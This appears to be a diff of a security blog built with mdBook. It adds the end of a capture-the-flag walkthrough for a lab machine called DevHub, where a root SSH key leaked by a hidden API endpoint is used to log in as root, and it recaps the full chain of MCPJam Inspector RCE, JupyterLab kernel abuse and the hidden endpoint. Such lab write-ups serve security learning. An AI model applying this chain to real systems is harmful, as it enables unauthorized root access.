+<h2 id="cleaning-up-and-cashing-in"><a class="header" href="#cleaning-up-and-cashing-in">Cleaning Up and Cashing In</a></h2>
+<p>The key came back with escaped <code>\n</code> sequences instead of real line breaks, so a quick pass converted those into actual newlines, saved it to a file, and locked down the permissions.</p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/saved.png" alt="saved"><span class="img-wrapper"><img src="images/DevHub/saved.png" alt="saved"></span></label></p>
+<p>Then, the moment of truth:</p>
+<pre><code class="language-bash">chmod 600 id_rsa
+ssh -i id_rsa root@devhub.htb
+</code></pre>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/fine.png" alt="fine"><span class="img-wrapper"><img src="images/DevHub/fine.png" alt="fine"></span></label></p>
+<p>And there it is: root, flag captured. 🏁</p>
+<h2 id="wrap-up"><a class="header" href="#wrap-up">Wrap-Up</a></h2>
+<p>This box was a genuinely great learning experience. MCP tooling and the MCPJam Inspector RCE got me in the door, JupyterLab kernel abuse via a hand-rolled WebSocket client (no libraries, just raw sockets and stubbornness) got me to analyst, and a sneaky hidden endpoint in a Flask-based “ops” API handed over root’s SSH key the moment I knew the magic words to ask it. Every step forced a bit more research than usual, which honestly made it more satisfying to finish.</p>
+<p>The biggest takeaway for me: “hidden” is not the same as “secured.” A tool left out of an API’s documentation or discovery endpoint is still reachable by anyone who can read the source or guess the name, and this box is a clean demonstration of exactly that.</p>
+<p>Hope you enjoyed the read as much as I enjoyed the box. 🚀</p>
+<div style="break-before: page; page-break-before: always;"></div>
 <h1 id="soc-lab-101"><a href="#soc-lab-101" class="header">SOC Lab 101</a></h1>
 <h2 id="security-operations-center-homelab-101"><a class="header" href="#security-operations-center-homelab-101">Security Operations Center Homelab 101</a></h2>
 <p>The goal of this lab is to build a functional SOC environment from scratch. Here is what we are working with:</p>
@@ -1519,6 +2226,22 @@ Set the aggregation to <strong>Terms</strong>, then choose your field. To know w
         <template id=fa-play><span class=fa-svg><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 384 512"><!--! Font Awesome Free 6.2.0 by @fontawesome - https://fontawesome.com License - https://fontawesome.com/license/free (Icons: CC BY 4.0, Fonts: SIL OFL 1.1, Code: MIT License) Copyright 2022 Fonticons, Inc. --><path d="M73 39c-14.8-9.1-33.4-9.4-48.5-.9S0 62.6 0 80V432c0 17.4 9.4 33.4 24.5 41.9s33.7 8.1 48.5-.9L361 297c14.3-8.7 23-24.2 23-41s-8.7-32.2-23-41L73 39z"/></svg></span></template>
         <template id=fa-clock-rotate-left><span class=fa-svg><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 512"><!--! Font Awesome Free 6.2.0 by @fontawesome - https://fontawesome.com License - https://fontawesome.com/license/free (Icons: CC BY 4.0, Fonts: SIL OFL 1.1, Code: MIT License) Copyright 2022 Fonticons, Inc. --><path d="M75 75L41 41C25.9 25.9 0 36.6 0 57.9V168c0 13.3 10.7 24 24 24H134.1c21.4 0 32.1-25.9 17-41l-30.8-30.8C155 85.5 203 64 256 64c106 0 192 86 192 192s-86 192-192 192c-40.8 0-78.6-12.7-109.7-34.4c-14.5-10.1-34.4-6.6-44.6 7.9s-6.6 34.4 7.9 44.6C151.2 495 201.7 512 256 512c141.4 0 256-114.6 256-256S397.4 0 256 0C185.3 0 121.3 28.7 75 75zm181 53c-13.3 0-24 10.7-24 24V256c0 6.4 2.5 12.5 7 17l72 72c9.4 9.4 24.6 9.4 33.9 0s9.4-24.6 0-33.9l-65-65V152c0-13.3-10.7-24-24-24z"/></svg></span></template>
 
+        <!-- Livereload script (if served using the cli tool) -->
+        <script>
+            const wsProtocol = location.protocol === 'https:' ? 'wss:' : 'ws:';
+            const wsAddress = wsProtocol + "//" + location.host + "/" + "__livereload";
+            const socket = new WebSocket(wsAddress);
+            socket.onmessage = function (event) {
+                if (event.data === "reload") {
+                    socket.close();
+                    location.reload();
+                }
+            };
+
+            window.onbeforeunload = function() {
+                socket.close();
+            }
+        </script>
 
 
         <script>
